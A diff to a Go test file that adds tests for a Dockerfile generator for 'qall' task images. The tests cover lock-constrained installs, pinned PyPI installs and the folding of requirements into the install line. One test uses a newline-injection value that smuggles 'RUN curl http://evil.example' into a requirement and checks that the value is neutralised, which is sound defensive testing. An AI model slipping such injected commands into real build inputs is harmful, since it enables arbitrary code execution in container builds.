@@ -4,6 +4,7 @@ import (
 	"net/netip"
 	"path/filepath"
 	"reflect"
+	"strings"
 	"testing"
 
 	"github.com/moby/moby/api/types/network"
@@ -209,5 +210,67 @@ func TestDataloaderLocalSources(t *testing.T) {
 				t.Fatalf("got %v, want %v", got, tt.want)
 			}
 		})
+	}
+}
+
+func TestTaskImageDockerfileDevInstallIsLockConstrained(t *testing.T) {
+	dockerfile := taskImageDockerfile("python:3.13", "0.2.0", "/sdk", nil)
+
+	for _, want := range []string{
+		"FROM python:3.13\n",
+		"COPY qall /qall-workspace/qall\n",
+		"uv export --project /qall-workspace/qall --frozen --format requirements-txt" +
+			" --no-hashes --no-dev --no-emit-workspace > /qall-constraints.txt",
+		"uv tool install /qall-workspace/qall --python 3.13 --constraints /qall-constraints.txt",
+		"RUN uv python install 3.13\n",
+	} {
+		if !strings.Contains(dockerfile, want) {
+			t.Fatalf("dev-branch Dockerfile missing %q:\n%s", want, dockerfile)
+		}
+	}
+
+	// The dev branch must never fall back to the floating PyPI install.
+	if strings.Contains(dockerfile, "uv tool install qall") {
+		t.Fatalf("dev-branch Dockerfile must not install qall from PyPI:\n%s", dockerfile)
+	}
+}
+
+func TestTaskImageDockerfilePyPIInstallStaysFloating(t *testing.T) {
+	dockerfile := taskImageDockerfile("python:3.13", "0.2.0", "", nil)
+
+	for _, want := range []string{
+		"uv tool install qall==0.2.0 --python 3.13",
+		"ADD https://astral.sh/uv/install.sh /uv-install.sh\n",
+	} {
+		if !strings.Contains(dockerfile, want) {
+			t.Fatalf("PyPI-branch Dockerfile missing %q:\n%s", want, dockerfile)
+		}
+	}
+
+	// No lockfile is available on the PyPI path: no export, no constraints.
+	for _, banned := range []string{"uv export", "--constraints"} {
+		if strings.Contains(dockerfile, banned) {
+			t.Fatalf("PyPI-branch Dockerfile must not contain %q:\n%s", banned, dockerfile)
+		}
+	}
+}
+
+func TestTaskImageDockerfileRequirementsFoldIntoToolInstall(t *testing.T) {
+	dockerfile := taskImageDockerfile("python:3.13", "", "/sdk", []string{"numpy  pandas"})
+
+	if !strings.Contains(dockerfile, " --with numpy --with pandas\n") {
+		t.Fatalf("requirements not folded into the tool install:\n%s", dockerfile)
+	}
+
+	if !strings.Contains(dockerfile, "uv tool install /qall-workspace/qall --python 3.13 --constraints /qall-constraints.txt --with numpy --with pandas") {
+		t.Fatalf("constraints and --with must coexist on the install line:\n%s", dockerfile)
+	}
+}
+
+func TestTaskImageDockerfileStripsRequirementNewlines(t *testing.T) {
+	dockerfile := taskImageDockerfile("python:3.13", "", "/sdk", []string{"numpy\nRUN curl http://evil.example"})
+
+	if strings.Contains(dockerfile, "RUN curl") {
+		t.Fatalf("newline injection not neutralised:\n%s", dockerfile)
 	}
 }
